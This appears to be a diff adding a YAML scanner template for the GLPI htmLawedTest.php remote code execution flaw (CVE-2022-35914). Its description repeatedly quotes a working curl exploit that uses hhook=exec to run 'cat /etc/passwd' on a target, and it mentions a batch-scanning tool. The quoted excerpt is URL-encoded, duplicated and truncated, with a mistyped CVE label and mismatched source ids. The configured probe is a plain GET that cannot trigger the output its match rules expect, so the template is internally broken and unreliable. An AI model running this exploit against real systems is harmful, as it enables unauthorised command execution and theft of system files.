@@ -1,0 +1,127 @@
+Id:
+VulnIde: 'vuln-Tss-6406'
+Name: 'GLPI htmLawedTest.php 远程代码执行漏洞（CVE-2022-35914）'
+CVEId: 'CVE-2022-35914'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/vendor/htmlawed/htmlawed/htmLawedTest.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】GLPI htmLawedTest.php 远程代码执行漏洞（CVE-2022-35914）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2022-35914%3C/h1%3E
+  %3Cp%3EGLPI 10.0.2中未经验证的RCE%3C/p%3E
+  %3Ch3%3EPoC%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecurl -s -d 'sid=foo&hhook=exec&text=cat /etc/passwd' -b 'sid=foo' http://{{HOST}}/vendor/htmlawed/htmlawed/htmLawedTest.php |egrep '\  \[[0-9]+\] =\>'| sed -E 's/\  \[[0-9]+\] =\> (.*)<br \/>/\1/'
+  %3C/pre%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ch1%3ECVE-2022-35914批量检测工具%3C/h1%3E
+  %3Cp%3E创建target.txt文件 把要检测的url导入进去 然后就可以开始批量检测%3C/p%3E
+  %3Cp%3E若出现错误请关闭代理%3C/p%3E
+  %3Cp%3E<！！！免责声明 本工具仅供授权下使用，禁止使用该项目进行违法操作，否则后果自负！！！>%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2022-35914
+  Unauthenticated RCE in GLPI 10.0.2
+  # PoC
+  ```
+  curl -s -d 'sid=foo&hhook=exec&text=cat /etc/passwd' -b 'sid=foo' http://{{HOST}}/vendor/htmlawed/htmlawed/htmLawedTest.php |egrep '\&nbsp; \[[0-9]+\] =\&gt;'| sed -E 's/\&nbsp; \[[0-9]+\] =\&gt; (.*)<br \/>/\1/'
+  ```
+  #UTE-2022-35914
+  GLPI 10.0.2中未经验证的RCE
+  # PoC
+  ```
+  curl -s -d 'sid=foo&hhook=exec&text=cat /etc/passwd' -b 'sid=foo' http://{{HOST}}/vendor/htmlawed/htmlawed/htmLawedTest.php |egrep '\&nbsp; \[[0-9]+\] =\&gt;'| sed -E 's/\&nbsp; \[[0-9]+\] =\&gt; (.*)<br \/>/\1/'
+  ```
+  # CVE-2022-35914批量检测工具
+  创建target.txt文件 把要检测的url导入进去 然后就可以开始批量检测
+  若出现错误请关闭代理
+  <！！！免责声明 本工具仅供授
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-13337）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=113337
+  https://github.com/Gabriel-Lima232/CVE-2022-35914
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: GLPI htmLawedTest.php 远程代码执行漏洞（CVE-2022-35914）
+    Description: |
+      【语料描述】GLPI htmLawedTest.php 远程代码执行漏洞（CVE-2022-35914）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2022-35914%3C/h1%3E
+      %3Cp%3EGLPI 10.0.2中未经验证的RCE%3C/p%3E
+      %3Ch3%3EPoC%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecurl -s -d 'sid=foo&hhook=exec&text=cat /etc/passwd' -b 'sid=foo' http://{{HOST}}/vendor/htmlawed/htmlawed/htmLawedTest.php |egrep '\  \[[0-9]+\] =\>'| sed -E 's/\  \[[0-9]+\] =\> (.*)<br \/>/\1/'
+      %3C/pre%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ch1%3ECVE-2022-35914批量检测工具%3C/h1%3E
+      %3Cp%3E创建target.txt文件 把要检测的url导入进去 然后就可以开始批量检测%3C/p%3E
+      %3Cp%3E若出现错误请关闭代理%3C/p%3E
+      %3Cp%3E<！！！免责声明 本工具仅供授权下使用，禁止使用该项目进行违法操作，否则后果自负！！！>%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2022-35914
+      Unauthenticated RCE in GLPI 10.0.2
+      # PoC
+      ```
+      curl -s -d 'sid=foo&hhook=exec&text=cat /etc/passwd' -b 'sid=foo' http://{{HOST}}/vendor/htmlawed/htmlawed/htmLawedTest.php |egrep '\&nbsp; \[[0-9]+\] =\&gt;'| sed -E 's/\&nbsp; \[[0-9]+\] =\&gt; (.*)<br \/>/\1/'
+      ```
+      #UTE-2022-35914
+      GLPI 10.0.2中未经验证的RCE
+      # PoC
+      ```
+      curl -s -d 'sid=foo&hhook=exec&text=cat /etc/passwd' -b 'sid=foo' http://{{HOST}}/vendor/htmlawed/htmlawed/htmLawedTest.php |egrep '\&nbsp; \[[0-9]+\] =\&gt;'| sed -E 's/\&nbsp; \[[0-9]+\] =\&gt; (.*)<br \/>/\1/'
+      ```
+      # CVE-2022-35914批量检测工具
+      创建target.txt文件 把要检测的url导入进去 然后就可以开始批量检测
+      若出现错误请关闭代理
+      <！！！免责声明 本工具仅供授
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-13337）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-13337)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-13337). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
